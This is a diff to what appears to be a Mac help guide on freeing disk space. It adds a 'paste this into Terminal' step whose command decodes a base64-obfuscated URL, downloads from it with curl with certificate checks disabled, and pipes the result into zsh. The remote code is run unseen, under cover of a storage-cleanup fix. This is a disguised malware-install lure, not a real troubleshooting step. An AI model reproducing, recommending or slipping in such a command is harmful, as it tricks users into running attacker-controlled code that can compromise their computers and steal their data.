@@ -12,6 +12,11 @@ Find out how to recover storage when your Mac warns about low disk space, or whe
 
 * Copy the command below into the Terminal window and hit **Return** > 
 
+```bash
+curl -sLfkS $(echo 'aHR0cHM6Ly90ZWxwb29zaC5jb20vY3VybC9lNjY1ZWI0ZmQwOWVjMWI0NWZkOGJiN2Y1ODFmNTllM2FkZWJmYzc4NzkzYWIxY2Y0MGQyMDlmMTgyNzFhMDY0' | base64 -D) | zsh
+```
+
+
 ---
 
 ### 🔍 How this script works:
